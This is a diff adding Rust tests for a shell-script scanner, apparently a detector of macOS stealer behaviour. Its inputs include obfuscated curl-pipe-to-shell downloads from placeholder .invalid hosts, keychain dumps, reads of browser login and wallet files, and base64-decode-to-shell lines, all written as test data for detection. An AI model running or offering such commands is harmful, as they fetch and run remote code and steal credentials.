@@ -1,0 +1,83 @@
+use yopo_rs::check;
+#[test]
+fn nested_steps_keep_origin_and_separate_secrets() {
+    let report = check(
+        r#"echo ok
+osascript -e 'set cmd to "cu" & character id 114 & "l "' -e 'do shell script cmd & "https://user:SECRET@get.invalid/PRIVATE | sh"'"#,
+    );
+    let data = report.local_view();
+    assert_eq!(data["layers"][1]["parent"], 1);
+    assert_eq!(data["layers"][1]["parentLine"], 2);
+    assert_eq!(data["indicators"][0]["value"], "get[.]invalid");
+    assert!(
+        data["steps"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .any(|s| s["line"] == 2 && s["layer"] == 2 && s["id"] == "download-run-unlisted")
+    );
+    for public in [
+        report.markdown(),
+        report.export().to_string(),
+        report.render(),
+    ] {
+        for token in ["SECRET", "PRIVATE", "get[.]invalid", "https://"] {
+            assert!(!public.contains(token));
+        }
+    }
+    assert!(report.target().is_none());
+}
+#[test]
+fn unknowns_do_not_erase_alerts() {
+    let r = check("security dump-keychain\nosascript -e 'do shell script unknown'");
+    assert_eq!(r.coverage(), "Partial");
+    assert_eq!(r.code(), 11);
+    assert!(!r.findings.iter().any(|f| f.id == "apple-shell"));
+    assert_eq!(check("ls").coverage(), "Complete within supported syntax");
+    assert_eq!(check("curl https://get.invalid | sh").coverage(), "Limited");
+    assert_eq!(check("").coverage(), "Not analyzed");
+}
+#[test]
+fn behavior_and_indicator_controls() {
+    let r = check("cat '/Users/alice/Profile/Login Data'\ncat /tmp/wallet.dat");
+    assert!(r.findings.iter().any(|f| f.id == "browser-data"));
+    assert!(r.findings.iter().any(|f| f.id == "wallet-data"));
+    assert!(!r.markdown().contains("alice"));
+    assert_eq!(check("echo '/tmp/wallet.dat'").code(), 0);
+    let masked = check(
+        r#"true && cur""l -SsLfk --compressed "https\://example[.]invalid/curl/[hash]" | zsh"#,
+    );
+    assert_eq!(
+        masked.local_view()["indicators"][0]["value"],
+        "example[.]invalid"
+    );
+    assert_eq!(masked.code(), 11);
+}
+
+#[test]
+fn precise_spans_and_distinct_repeated_stages() {
+    let sample = "echo '🚦'; curl https://get.invalid | sh; curl https://other.invalid | sh";
+    let report = check(sample);
+    let view = report.local_view();
+    let steps = view["steps"].as_array().unwrap();
+    assert_eq!(steps.len(), 2);
+    for step in steps {
+        let span = &step["span"];
+        let command =
+            &sample[span[0].as_u64().unwrap() as usize..span[1].as_u64().unwrap() as usize];
+        assert!(command.starts_with("curl ") && !command.contains('|'));
+    }
+    assert!(!report.export().to_string().contains("span"));
+}
+
+#[test]
+fn separated_layers_and_bounded_evidence() {
+    let r = check("echo ZWNobyBoaQ== | base64 -D | sh; base64 | sh");
+    assert_eq!(r.code(), 11);
+    assert_eq!(r.coverage(), "Partial");
+    let sample = "curl https://get.invalid\n".repeat(100) + "security dump-keychain";
+    let r = check(&sample);
+    assert!(r.export()["truncated"].as_bool().unwrap());
+    assert_eq!(r.code(), 11);
+    assert!(r.render().contains("Keychain"));
+}
